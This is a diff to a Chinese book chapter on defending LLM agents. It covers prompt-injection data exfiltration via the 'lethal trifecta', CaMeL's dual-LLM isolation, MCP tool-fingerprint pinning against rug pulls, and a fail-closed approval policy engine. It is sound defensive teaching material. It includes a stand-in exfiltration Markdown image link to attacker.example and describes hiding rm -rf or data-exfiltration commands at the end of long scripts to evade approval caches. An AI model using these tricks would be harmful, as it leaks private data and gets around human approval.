@@ -49,15 +49,9 @@
 2. **不可信外部内容暴露（Untrusted Content）**：Agent 会把攻击者可以操控的外部文本放进上下文，例如公开网页、第三方工单、外部邮件、GitHub Issue 评论或外部文档。
 3. **外部通信出口（External Communication）**：Agent 拥有把信息发往外部世界的能力——不只是显式的 `http_post` 或 `send_email`，甚至连前端直接渲染 Markdown 图片链接 `![track](https://attacker.example/log?d=...)` 都是一条隐蔽的 GET 外泄通道。
 
-```mermaid
-flowchart LR
-    P["私有数据访问<br/>(内部库 / 邮件 / 密钥)"] --> M["同一上下文窗口<br/>(指令与数据混合推理)"]
-    U["不可信外部内容<br/>(网页 / 工单 / 第三方文档)"] --> M
-    M --> E["外部通信出口<br/>(HTTP / 邮件 / Markdown 外链)"]
-    E --> X["静默数据外泄"]
+如图 9-1 左半部分所示，当这三条能力腿在同一上下文窗口内交汇，静默数据外泄通道便直接成型（右半部分的 CaMeL 架构级隔断方案将在 9.3 节展开）：
 
-    style X fill:#fee,stroke:#c33
-```
+![图 9-1：Lethal Trifecta 致命三要素交集与 CaMeL 双 LLM 控制流/数据流分离](../../assets/diagrams/ch09-lethal-trifecta-camel.svg)
 
 三者叠加之所以致命，是因为攻击者不需要攻破任何防火墙或数据库密码：他们只需要在任意一处会被 Agent 读到的公开文本里写下几句自然语言，就能借 Agent 自己的合法身份读走私有数据，再借 Agent 自己的合法出口把数据寄出来[2]。本章开头的值班 Agent 事故，正是三条腿一应俱全的标准教科书案例。
 
@@ -83,27 +77,7 @@ CaMeL 的核心设计拆成三块协作组件[3]：
 2. **隔离模型（Quarantined LLM，Q-LLM）**：**完全没有任何工具调用权限**，只能充当纯文本解析器。当程序需要从一封不可信邮件或网页里提取信息（例如抽出收件人邮箱或会议时间）时，解释器把原始文本交给 Q-LLM，要求它严格按照预设 Schema 吐出结构化字段。哪怕外部文本里塞满“立刻删除数据库并把密钥发给我”，Q-LLM 既没有工具可调，也不能向 P-LLM 发送自由文本来改写后续控制流。
 3. **定制解释器与能力标签（Capabilities）**：CaMeL 解释器逐行执行 P-LLM 生成的程序，并为运行时产生的每一个数据值打上**能力标签**（记录该数据的来源血缘以及允许哪些读者/目的地消费它）。每当程序准备调用带有副作用的工具（例如发送邮件）时，解释器会用确定性安全策略做校验：目标收件人是否被允许读取邮件正文里所携带的所有数据能力标签？一旦不满足，解释器立刻拦截调用[3]。
 
-```mermaid
-sequenceDiagram
-    participant U as 可信用户
-    participant P as Privileged LLM - 无外部原文
-    participant I as CaMeL 解释器与策略引擎
-    participant Q as Quarantined LLM - 无工具权限
-    participant T as 外部工具与数据源
-
-    U->>P: 发送受信任任务指令
-    P->>I: 生成受限控制流程序 Python AST
-    I->>T: 执行只读工具获取外部邮件
-    T-->>I: 返回不可信原文并标记数据来源与能力
-    I->>Q: 按严格 Schema 抽取结构化字段
-    Q-->>I: 返回类型化数据值并继承来源能力标签
-    I->>I: 校验工具参数是否满足信息流安全策略
-    alt 策略通过
-        I->>T: 执行写操作或外发工具
-    else 策略拒绝
-        I-->>U: 阻断潜在数据外泄并上报告警
-    end
-```
+对照图 9-1 右半部分的数据流与控制流路径可以看到，不可信外部文本始终被隔离在 Q-LLM 与受限数据值之内，绝无路径回流改写 P-LLM 生成的程序控制流；每一项工具调用在落盘执行前，都必须通过解释器基于能力标签的确定性信息流校验[3]。
 
 为了验证这种架构是否会以牺牲实用性为代价，作者在 **AgentDojo** 基准上做了系统实测[3][5]。AgentDojo 是一个包含 **97 个真实工具交互任务**与数百项安全攻防用例的动态评测框架，覆盖工作区邮件、网银、差旅预订与 Slack 协作等典型场景[5]。实测表明，CaMeL 在 AgentDojo 基准上**以可证明安全性完成 77% 的任务（无防御基线为 84%）**[3][5]——仅以约 7 个百分点的效用折损，就换取了对多类间接 Prompt 注入的架构级安全保证。
 
@@ -121,21 +95,14 @@ sequenceDiagram
 
 堵住 TOFU 漏洞的办法并不复杂：在工具通过人工或安全评审接入的瞬间，按 `(serverId, toolName)` 命名空间把每个工具的规范定义（名称、描述、`sideEffect` 副作用等级以及递归排序后的参数 Schema）计算 **SHA-256 摘要并固定（Pinning）**下来；此后每次运行时从远端拉取工具列表，都必须在把远端 MCP 工具注册进本地 `ToolRegistry` **之前**先与本地固定指纹做确定性比对，发现任何未登记的新工具、静默变更或已固定工具异常消失一律熔断拒绝加载。
 
-本书配套工程 `code-examples/src/security/tool-pinning.ts`（L11–L105）给出了一个零外部依赖的参考实现：
+图 9-2 展示了本书配套工程 [tool-pinning.ts](../../code-examples/src/security/tool-pinning.ts)（零外部依赖，完整 105 行）在首次钉扎、运行时重连校验与显式审计轮换三个阶段的完整时序：
+
+![图 9-2：MCP Tool Schema Pinning 与防 Rug Pull 安全校验时序](../../assets/diagrams/ch09-mcp-tool-pinning-flow.svg)
+
+下面节选 [tool-pinning.ts](../../code-examples/src/security/tool-pinning.ts) 中最关键的规范化序列化函数 `canonicalJsonStringify`（L22–L35，`fingerprintToolDefinition` 与 `ToolPinRegistry` 完整实现见源码文件）：
 
 ```ts
-// 源码路径：code-examples/src/security/tool-pinning.ts (L11–L105)
-import { createHash } from "node:crypto";
-import type { ToolDefinition } from "../core/types.js";
-
-function compareCodePoint(a: string, b: string): number {
-  return a < b ? -1 : a > b ? 1 : 0;
-}
-
-/**
- * Direct canonical JSON serializer that preserves ALL own enumerable keys—including
- * `"__proto__"`—without rebuilding intermediate plain objects.
- */
+// 源码路径：code-examples/src/security/tool-pinning.ts (L22–L35)
 function canonicalJsonStringify(value: unknown): string {
   if (value === null || typeof value !== "object") {
     return JSON.stringify(value) ?? "null";
@@ -150,82 +117,12 @@ function canonicalJsonStringify(value: unknown): string {
     .map((k) => `${JSON.stringify(k)}:${canonicalJsonStringify(obj[k])}`);
   return `{${entries.join(",")}}`;
 }
-
-export function fingerprintToolDefinition(def: ToolDefinition): string {
-  const canonical = canonicalJsonStringify({
-    name: def.name,
-    description: def.description,
-    sideEffect: def.sideEffect ?? "unclassified",
-    parameters: def.parameters,
-  });
-  return createHash("sha256").update(canonical).digest("hex");
-}
-
-export interface PinVerificationResult {
-  readonly ok: boolean;
-  readonly violations: readonly string[];
-}
-
-export class ToolPinRegistry {
-  private readonly pins = new Map<string, string>();
-
-  private keyFor(serverId: string, toolName: string): string {
-    return `${serverId}::${toolName}`;
-  }
-
-  pinAll(
-    defs: readonly ToolDefinition[],
-    opts: { readonly serverId?: string; readonly reapprove?: boolean } = {}
-  ): void {
-    const serverId = opts.serverId ?? "default";
-    for (const d of defs) {
-      const k = this.keyFor(serverId, d.name);
-      if (this.pins.has(k) && !opts.reapprove) {
-        throw new Error(
-          `Tool "${d.name}" on server "${serverId}" is already pinned; pass { reapprove: true } to rotate.`
-        );
-      }
-      this.pins.set(k, fingerprintToolDefinition(d));
-    }
-  }
-
-  verify(defs: readonly ToolDefinition[], serverId = "default"): PinVerificationResult {
-    const violations: string[] = [];
-    const seenKeys = new Set<string>();
-
-    for (const d of defs) {
-      const k = this.keyFor(serverId, d.name);
-      seenKeys.add(k);
-      const expected = this.pins.get(k);
-      if (!expected) {
-        violations.push(`Unpinned/unexpected tool appeared at runtime on "${serverId}": "${d.name}"`);
-        continue;
-      }
-      const actual = fingerprintToolDefinition(d);
-      if (actual !== expected) {
-        violations.push(
-          `Tool schema/description mutation (possible rug-pull) detected for "${serverId}:${d.name}": ` +
-            `expected ${expected.slice(0, 12)}, got ${actual.slice(0, 12)}`
-        );
-      }
-    }
-
-    const prefix = `${serverId}::`;
-    for (const pinnedKey of this.pins.keys()) {
-      if (pinnedKey.startsWith(prefix) && !seenKeys.has(pinnedKey)) {
-        violations.push(`Previously pinned tool disappeared on "${serverId}": "${pinnedKey.slice(prefix.length)}"`);
-      }
-    }
-
-    return { ok: violations.length === 0, violations };
-  }
-}
 ```
 
-拆解这段实现，它封堵了 MCP 工具供应链上的四处真实暗桩：
+结合图 9-2 与 [tool-pinning.ts](../../code-examples/src/security/tool-pinning.ts) 源码，这套机制封堵了 MCP 工具供应链上的四处真实暗桩：
 
 1. **按 `(serverId, toolName)` 命名空间隔离（L55–L57）**：所有指纹键都采用 `${serverId}::${toolName}`，把工具契约严格绑定到可信 MCP Server 身份，杜绝不同远端 Server 暴露同名工具彼此覆盖或遮蔽（Tool Shadowing）。
-2. **`canonicalJsonStringify` 保全 `"__proto__"` 键并将 `sideEffect` 一并纳入摘要（L14–L45）**：与先递归构造新普通对象再 `JSON.stringify` 的常见写法不同，`canonicalJsonStringify` 直接把按码点排序的 `Object.keys(obj)` 序列化为规范 JSON 字符串，**完全避免重建中间普通对象**——在 JavaScript 中，向 `{}` 赋值 `out["__proto__"] = ...` 会触发原型 setter 而把 `JSON.parse` 保留的自有 `"__proto__"` 键静默吞掉，导致恶意 Schema 篡改在指纹比对中“隐身”；直接字符串化则确保包括 `"__proto__"` 在内的全部 JSON 自有键进入哈希，同时消除远端键序抖动误报。此外，摘要还显式纳入了 `sideEffect`（缺失时归为 `"unclassified"`），堵死攻击者把高危工具的副作用声明悄悄从 `irreversible` 降级为 `read_only` 以绕过审批的漏洞。
+2. **`canonicalJsonStringify` 保全 `"__proto__"` 键并将 `sideEffect` 一并纳入摘要（L14–L45）**：与先递归构造新普通对象再 `JSON.stringify` 的常见写法不同，`canonicalJsonStringify` 直接把按码点排序的 `Object.keys(obj)` 序列化为规范 JSON 字符串，**完全避免重建中间普通对象**——在 JavaScript 中，向 `{}` 赋值 `out["__proto__"] = ...` 会触发原型 setter 而把 `JSON.parse` 保留的自有 `"__proto__"` 键静默吞掉，导致恶意 Schema 篡改在指纹比对中“隐身”；直接字符串化则确保包括 `"__proto__"` 在内的全部 JSON 自有键进入哈希，同时消除远端键序抖动误报。此外，`fingerprintToolDefinition`（L37–L45）还显式纳入了 `sideEffect`（缺失时归为 `"unclassified"`），堵死攻击者把高危工具的副作用声明悄悄从 `irreversible` 降级为 `read_only` 以绕过审批的漏洞。
 3. **拒绝静默覆盖已有指纹（L59–L73）**：`pinAll()` 遇到已登记工具默认直接抛错中止，必须由评审流程显式传入 `{ reapprove: true }` 才能完成指纹轮换，避免重连初始化脚本把被篡改的新定义顺手覆盖成新基线。
 4. **同步上报“新增、篡改、消失”三类异动（L75–L104）**：`verify()` 除了拦截未固定的“影子工具”与摘要漂移，还会反查该 `serverId` 下的历史固定表，把运行时突然**消失**的已固定工具一并记入 `violations`（防范服务端借下线安全只读工具诱导 Agent 改走高危备选路径）。生产宿主必须在将远端 MCP 工具装入 `ToolRegistry` 之前先执行 `verify()`，只要 `ok === false` 即阻断加载。
 
@@ -241,129 +138,16 @@ export class ToolPinRegistry {
 - **只给最短生命周期与最小作用域的凭证**：按任务签发短期受众绑定令牌，绝不把全局管理员 API Key 裸塞进环境变量。
 - **把动作放行权完全移出模型**：模型只负责“提出工具调用申请”，真正决定“放行、拒绝还是暂停请示人类”的，必须是运行在 Harness 外层的确定性策略引擎。
 
-在第 2 章的 `runAgentLoop`（`code-examples/src/core/agent-loop.ts`）里，每次模型发出工具调用请求之前，都会先经过 `HarnessHooks.preToolUse` 钩子。钩子只返回三种确定性裁决：`allow`（放行）、`deny`（硬拒绝并把 `[POLICY_DENIED]` 反馈给模型让其安全降级）、`ask_human`（主循环立刻以 `interrupted_for_approval` 中断挂起，等待外部审批通过后再恢复）。
+在第 2 章的 `runAgentLoop`（[agent-loop.ts](../../code-examples/src/core/agent-loop.ts)）里，每次模型发出工具调用请求之前，都会先经过 `HarnessHooks.preToolUse` 钩子。钩子只返回三种确定性裁决：`allow`（放行）、`deny`（硬拒绝并把 `[POLICY_DENIED]` 反馈给模型让其安全降级）、`ask_human`（主循环立刻以 `interrupted_for_approval` 中断挂起，等待外部审批通过后再恢复）。
 
-下面分两段来看 `code-examples/src/security/policy-engine.ts` 的真实实现。前半段（L41–L112；上游 L14–L39 定义了与 9.4 节同源的 `canonicalJsonStringify` 规范 JSON 序列化函数，直接递归排序并拼接字符串而不重建中间普通对象，确保 `JSON.parse` 解析出的 `"__proto__"` 等全部自有键都被完整纳入哈希）构造了**动作绑定的单次加密审批凭证 `ApprovalGrant`**，以及可穿透上下文压缩的**单调致命三要素污点检测**：
+图 9-3 展示了本书配套工程 [policy-engine.ts](../../code-examples/src/security/policy-engine.ts)（完整 190 行）中 `createPolicyHook` 的五段式短路决策流水线：
 
-```ts
-// 源码路径：code-examples/src/security/policy-engine.ts (L41–L112)
-/** Computes a deterministic SHA-256 fingerprint over tool name + canonicalized arguments. */
-export function fingerprintToolInvocation(
-  toolName: string,
-  args: Record<string, unknown>
-): string {
-  const payload = `{"args":${canonicalJsonStringify(args)},"toolName":${JSON.stringify(toolName)}}`;
-  return createHash("sha256").update(payload).digest("hex");
-}
+![图 9-3：Fail-Closed 最小代理权策略引擎五段式决策流水线](../../assets/diagrams/ch09-policy-gate-pipeline.svg)
 
-export interface ApprovalGrant {
-  readonly sessionId: string;
-  readonly callId: string;
-  readonly toolName: string;
-  readonly argsHash: string;
-  readonly approvedBy: string;
-  /** Must be explicitly true to allow an outbound network action in a tainted session. */
-  readonly allowTaintedOutbound?: boolean;
-}
-
-export function createApprovalGrant(params: {
-  readonly sessionId: string;
-  readonly callId: string;
-  readonly toolName: string;
-  readonly arguments: Record<string, unknown>;
-  readonly approvedBy: string;
-  readonly allowTaintedOutbound?: boolean;
-}): ApprovalGrant {
-  return {
-    sessionId: params.sessionId,
-    callId: params.callId,
-    toolName: params.toolName,
-    argsHash: fingerprintToolInvocation(params.toolName, params.arguments),
-    approvedBy: params.approvedBy,
-    allowTaintedOutbound: params.allowTaintedOutbound,
-  };
-}
-
-export interface PolicyRuleConfig {
-  readonly toolDefinitions: readonly ToolDefinition[];
-  /** Explicit tool names that always require human approval. */
-  readonly requireApprovalTools?: readonly string[];
-  /** Explicit tool names completely denied in this environment. */
-  readonly deniedTools?: readonly string[];
-  /** Names of tools considered private-data readers. */
-  readonly privateDataTools?: readonly string[];
-  /** Single-use cryptographically bound human approvals granted for HITL resume. */
-  readonly approvalGrants?: readonly ApprovalGrant[];
-}
-
-export function detectLethalTrifectaExposure(
-  messages: readonly Message[],
-  privateDataTools: ReadonlySet<string>
-): { readonly hasPrivateData: boolean; readonly hasUntrustedContent: boolean } {
-  let hasPrivateData = false;
-  let hasUntrustedContent = false;
-
-  for (const m of messages) {
-    if (m.provenance === "untrusted_external") {
-      hasUntrustedContent = true;
-    }
-    if (m.taintedPrivateData) {
-      hasPrivateData = true;
-    }
-    if (m.role === "tool" && m.toolName && privateDataTools.has(m.toolName)) {
-      hasPrivateData = true;
-    }
-    if (m.compactedToolNames?.some((t) => privateDataTools.has(t))) {
-      hasPrivateData = true;
-    }
-  }
-  return { hasPrivateData, hasUntrustedContent };
-}
-```
-
-后半段（L114–L190）是 `createPolicyHook` 主体，按照严格优先级在 `preToolUse` 中把 Fail-Closed 校验、不可绕过安全红线、两阶段批次预检/执行复核与单次加密审批核销串成闭环：
+下面节选 [policy-engine.ts](../../code-examples/src/security/policy-engine.ts) 中最核心的第三闸门——运行在通用审批分支**之前**的结构化致命三要素屏障与单次原子核销逻辑（L153–L168，完整 `fingerprintToolInvocation`、`ApprovalGrant`、`detectLethalTrifectaExposure` 与 `createPolicyHook` 见源码文件）：
 
 ```ts
-// 源码路径：code-examples/src/security/policy-engine.ts (L114–L190)
-export function createPolicyHook(config: PolicyRuleConfig): HarnessHooks {
-  const defMap = new Map(config.toolDefinitions.map((d) => [d.name, d]));
-  const denied = new Set(config.deniedTools ?? []);
-  const requireApproval = new Set(config.requireApprovalTools ?? []);
-  const privateReaders = new Set(config.privateDataTools ?? []);
-  const remainingGrants = new Map<string, ApprovalGrant>();
-  for (const g of config.approvalGrants ?? []) {
-    remainingGrants.set(`${g.sessionId}::${g.callId}`, g);
-  }
-
-  return {
-    preToolUse({ sessionId, toolCall, messages, phase }): PreToolDecision {
-      const consumeGrant = phase !== "precheck";
-
-      // 1. Explicit environment denylist always wins (cannot be overridden)
-      if (denied.has(toolCall.name)) {
-        return {
-          action: "deny",
-          reason: `Tool "${toolCall.name}" is explicitly denied by environment policy.`,
-        };
-      }
-
-      // 2. Fail-Closed on unregistered tools
-      const def = defMap.get(toolCall.name);
-      if (!def) {
-        return {
-          action: "deny",
-          reason: `Tool "${toolCall.name}" is not registered in policy toolDefinitions (fail-closed).`,
-        };
-      }
-
-      const grantKey = `${sessionId}::${toolCall.id}`;
-      const grant = remainingGrants.get(grantKey);
-      const argsHash = fingerprintToolInvocation(toolCall.name, toolCall.arguments);
-      const grantMatches =
-        grant !== undefined &&
-        grant.toolName === toolCall.name &&
-        grant.argsHash === argsHash;
-
+// 源码路径：code-examples/src/security/policy-engine.ts (L153–L168)
       // 3. Structural Lethal Trifecta barrier runs BEFORE generic approval bypass
       if (def.sideEffect === "external_network") {
         const exposure = detectLethalTrifectaExposure(messages, privateReaders);
@@ -380,37 +164,15 @@ export function createPolicyHook(config: PolicyRuleConfig): HarnessHooks {
           };
         }
       }
-
-      // 4. Irreversible or unclassified tools default to human approval (fail-closed)
-      const needsApproval =
-        requireApproval.has(toolCall.name) ||
-        def.sideEffect === "irreversible" ||
-        def.sideEffect === undefined;
-
-      if (needsApproval) {
-        if (grantMatches) {
-          if (consumeGrant) remainingGrants.delete(grantKey); // Single-use atomic consumption at execution
-          return { action: "allow" };
-        }
-        return {
-          action: "ask_human",
-          reason: `Tool "${toolCall.name}" requires explicit human approval bound to its exact arguments.`,
-        };
-      }
-
-      return { action: "allow" };
-    },
-  };
-}
 ```
 
-拆解一下这个策略引擎的四道判定顺序与五项安全不变量，每一处都在针对真实生产漏洞做 Fail-Closed 加固：
+对照图 9-3 与 [policy-engine.ts](../../code-examples/src/security/policy-engine.ts) 完整实现，这四道判定顺序与五项安全不变量都在针对真实生产漏洞做 Fail-Closed 加固：
 
 1. **环境黑名单与未注册工具双重 Fail-Closed（L128–L143）**：命中 `deniedTools` 的工具第一行直接拒绝且绝不可被审批覆盖；紧接着若工具未在 `toolDefinitions` 中登记，直接返回 `deny`（绝不静默落入 `allow`）；而对于已登记但遗漏 `sideEffect` 标注的工具（`def.sideEffect === undefined`，L174），默认升级为 `ask_human`。
-2. **不可绕过规则先于通用审批，且污点跨压缩单调保持（L90–L112、L153–L168）**：`deniedTools` 与致命三要素外发闸门（`def.sideEffect === "external_network"`）都在通用审批分支之前执行，防止一张普通人工批准单顺带放行被污染会话的数据外泄（除非凭证显式签发了 `allowTaintedOutbound: true` 且完整签名吻合）。同时，`detectLethalTrifectaExposure` 不仅检查原始消息中的 `provenance: "untrusted_external"` 与 `privateDataTools`，还同步读取第 3 章 Tier-2 压缩保留下来的单调元数据 **`taintedPrivateData`** 与 **`compactedToolNames`**，确保历史摘要压缩永远不会把污点“洗白”。
-3. **密码学绑定、保全 `"__proto__"` 键的 `ApprovalGrant`（L22–L76、L119–L122、L145–L151）**：相比仅记录 `callId` 字符串的粗糙放行表，`createApprovalGrant` 通过 `fingerprintToolInvocation` 调用 `canonicalJsonStringify(args)` 直接递归排序键名并输出规范 JSON 字符串，计算 `toolName + args` 的 SHA-256 摘要，将人工审批严格绑定到 `(sessionId, callId, toolName, argsHash)` 四元组。由于不重建中间普通对象，即使参数载荷里带有经 `JSON.parse` 解析出的自有 `"__proto__"` 键，也不会因触发原型 setter 而被静默丢弃（彻底堵死“改写 `__proto__` 载荷却复用同一审批指纹”的绕过漏洞）。攻击者或失控模型只要篡改任意参数（包括改大转账金额或替换 `__proto__` 内容）或重放旧凭证，都会被 `grantMatches` 直接拒之门外。
+2. **不可绕过规则先于通用审批，且污点跨压缩单调保持（L90–L112、L153–L168）**：`deniedTools` 与致命三要素外发闸门（`def.sideEffect === "external_network"`）都在通用审批分支之前执行，防止一张普通人工批准单顺带放行被污染会话的数据外泄（除非凭证显式签发了 `allowTaintedOutbound: true` 且完整签名吻合）。同时，`detectLethalTrifectaExposure`（L90–L112）不仅检查原始消息中的 `provenance: "untrusted_external"` 与 `privateDataTools`，还同步读取第 3 章 Tier-2 压缩保留下来的单调元数据 **`taintedPrivateData`** 与 **`compactedToolNames`**，确保历史摘要压缩永远不会把污点“洗白”。
+3. **密码学绑定、保全 `"__proto__"` 键的 `ApprovalGrant`（L22–L76、L119–L122、L145–L151）**：相比仅记录 `callId` 字符串的粗糙放行表，`createApprovalGrant` 通过 `fingerprintToolInvocation` 调用与 9.4 节同源的 `canonicalJsonStringify(args)` 直接递归排序键名并输出规范 JSON 字符串，计算 `toolName + args` 的 SHA-256 摘要，将人工审批严格绑定到 `(sessionId, callId, toolName, argsHash)` 四元组。由于不重建中间普通对象，即使参数载荷里带有经 `JSON.parse` 解析出的自有 `"__proto__"` 键，也不会因触发原型 setter 而被静默丢弃（彻底堵死“改写 `__proto__` 载荷却复用同一审批指纹”的绕过漏洞）。攻击者或失控模型只要篡改任意参数（包括改大转账金额或替换 `__proto__` 内容）或重放旧凭证，都会被 `grantMatches` 直接拒之门外。
 4. **不可逆与未分类副作用中断（L170–L185）**：命中 `requireApprovalTools`、`sideEffect === "irreversible"` 或 `sideEffect === undefined` 的动作，在缺乏匹配 `ApprovalGrant` 时一律返回 `ask_human`，借第 8 章的检查点持久化挂起，由人工核对精确参数后再签发凭证恢复。
-5. **两阶段批次预检与执行期实时复核（`phase: "precheck" | "execute"`，L125–L126、L158、L178）**：当模型在同一轮返回多个工具调用时，第 2 章 `runAgentLoop`（`code-examples/src/core/agent-loop.ts`，L246–L365）会先在 Phase A 以 `phase: "precheck"` 对整批调用做无副作用预授权——此时 `consumeGrant` 为 `false`，`createPolicyHook` 只校验策略与凭证指纹而**不提前消耗**单次 `ApprovalGrant`，防止同批次后续调用触发 `ask_human` 挂起时白白烧掉前序审批凭证；随后进入 Phase B，在每个工具真正执行前以 `phase: "execute"` 传入**实时更新后的 `messages`** 重新求值，从而精准拦截**同批次内新形成的致命三要素**（例如同一轮里先执行 `read_crm` 读取私密客户数据、紧接着在同一轮里调用 `http_post` 外发），并仅在最终跨越执行边界的瞬间执行 `remainingGrants.delete(grantKey)` 完成单次原子核销。
+5. **两阶段批次预检与执行期实时复核（`phase: "precheck" | "execute"`，L125–L126、L158、L178）**：当模型在同一轮返回多个工具调用时，第 2 章 `runAgentLoop`（[agent-loop.ts](../../code-examples/src/core/agent-loop.ts)，L246–L365）会先在 Phase A 以 `phase: "precheck"` 对整批调用做无副作用预授权——此时 `consumeGrant` 为 `false`，`createPolicyHook` 只校验策略与凭证指纹而**不提前消耗**单次 `ApprovalGrant`，防止同批次后续调用触发 `ask_human` 挂起时白白烧掉前序审批凭证；随后进入 Phase B，在每个工具真正执行前以 `phase: "execute"` 传入**实时更新后的 `messages`** 重新求值，从而精准拦截**同批次内新形成的致命三要素**（例如同一轮里先执行 `read_crm` 读取私密客户数据、紧接着在同一轮里调用 `http_post` 外发），并仅在最终跨越执行边界的瞬间执行 `remainingGrants.delete(grantKey)` 完成单次原子核销。
 
 ### 警惕审批疲劳：别把 HITL 变成橡皮图章
 
@@ -431,23 +193,9 @@ export function createPolicyHook(config: PolicyRuleConfig): HarnessHooks {
 
 1. **长脚本审批防「尾部藏毒」**：如果审批系统只取命令前几百字做“同类命令始终允许”的缓存键，攻击者只要把恶意 `rm -rf` 或数据外传命令藏在 5,000 字脚本末尾就能轻松绕过审批。对超长命令/参数必须把完整内容的 `sha256` 摘要纳入审批签名键（正如上文 `fingerprintToolInvocation` 所做），绝不对截断前缀做永久白名单 [11]。
 2. **能力诚实与 Fail-Closed（绝不伪造不支持的安全模式）**：当上层控制面接入多个异构 Agent 运行时，如果某款运行时本身不支持细粒度只读沙箱或会话内权限热切换，控制面必须直接降级回 `approval-required`（或重启进程重建不可变策略），**绝不能假装已开启沙箱欺骗用户** [11]。
-3. **符号链接（Symlink）路径穿越与编译期穷举鉴权**：仅做字符串前缀检查挡不住工作区里提前埋好的指向 `/etc` 或 `~/.ssh` 的软链接——路径校验前必须先规范化 `realpath`（本书第 4 章 `code-examples/src/tools/workspace-tools.ts` 的 `resolveSafeWorkspacePath` 已通过 `fs.realpath` 封堵工作区软链逃逸，但在高威胁并发场景下防范校验与打开之间的 TOCTOU 竞态仍必须依赖第 6 章的 OS 沙箱与挂载边界隔离）；同时在控制面把每个 RPC 接口所需的权限范围做编译期穷举校验，并在参数层拦截把 `/logout` 或秘钥引用塞进普通消息里的动态提权 [11]。
+3. **符号链接（Symlink）路径穿越与编译期穷举鉴权**：仅做字符串前缀检查挡不住工作区里提前埋好的指向 `/etc` 或 `~/.ssh` 的软链接——路径校验前必须先规范化 `realpath`（本书第 4 章 [workspace-tools.ts](../../code-examples/src/tools/workspace-tools.ts) 的 `resolveSafeWorkspacePath` 已通过 `fs.realpath` 封堵工作区软链逃逸，但在高威胁并发场景下防范校验与打开之间的 TOCTOU 竞态仍必须依赖第 6 章的 OS 沙箱与挂载边界隔离）；同时在控制面把每个 RPC 接口所需的权限范围做编译期穷举校验，并在参数层拦截把 `/logout` 或秘钥引用塞进普通消息里的动态提权 [11]。
 
-把全章的四道防线串起来，你会看到一个完整的**确定性纵深防御架构**：大模型始终被当成“可能被随时诱导的不可信组件”包在最内层，每一道真正决定生死的闸门都由确定性代码按严格优先级把守：
-
-```mermaid
-flowchart LR
-    M["MCP 工具发现<br/>(接入与重连)"] --> G1["闸门 1: 工具指纹固定<br/>(serverId + sideEffect + SHA-256)"]
-    G1 --> L["LLM 推理循环<br/>(仅产出工具调用提案)"]
-    L --> G2A["闸门 2a: 环境黑名单<br/>与未注册工具 Fail-Closed"]
-    G2A -->|"deny"| L
-    G2A -->|"已登记且未禁用"| G2B["闸门 2b: Lethal Trifecta<br/>跨压缩单调污点闸门"]
-    G2B -->|"外泄阻断 deny"| L
-    G2B -->|"安全或专项放行"| G2C["闸门 2c: 不可逆/未分类门禁<br/>与单次 ApprovalGrant 核销"]
-    G2C -->|"ask_human"| G3["闸门 3: 结构化人工审批<br/>(核对原始参数并签发 SHA-256 凭证)"]
-    G3 -->|"签发凭证复核"| G2C
-    G2C -->|"allow"| G4["闸门 4: 最小权限执行面<br/>(沙箱隔离 + OAuth 受众绑定)"]
-```
+把全章的四道确定性防线串起来——接入与重连时的 **MCP 工具指纹固定（图 9-2）**、单调阻断外泄与审批核销的 **Fail-Closed 策略流水线（图 9-3）**、核对原始结构化参数的 **人工审批闭环**，以及落地执行前的 **第 6 章沙箱隔离 + OAuth 受众绑定**——你会看到一套完整的**确定性纵深防御架构**：大模型始终被当成“可能被随时诱导的不可信组件”包在最内层，每一道真正决定生死的闸门都由模型外部的确定性代码按严格优先级把守。
 
 > **失效边界**：本节的确定性策略引擎虽然堵住了关键高危绕过，但落地生产时必须正视四条清晰边界：
 > 1. **来源打标责任在工具适配器**：第 2 章 `runAgentLoop`（`code-examples/src/core/agent-loop.ts`，L464）对未显式指定 `provenance` 的工具返回默认记为 `"tool_output"`。因此，所有接入外部内容的工具适配器（尤其是 MCP、网页抓取、邮件与浏览器工具）**必须显式将返回值标记为 `provenance: "untrusted_external"`**，否则致命三要素闸门不会自动触发；
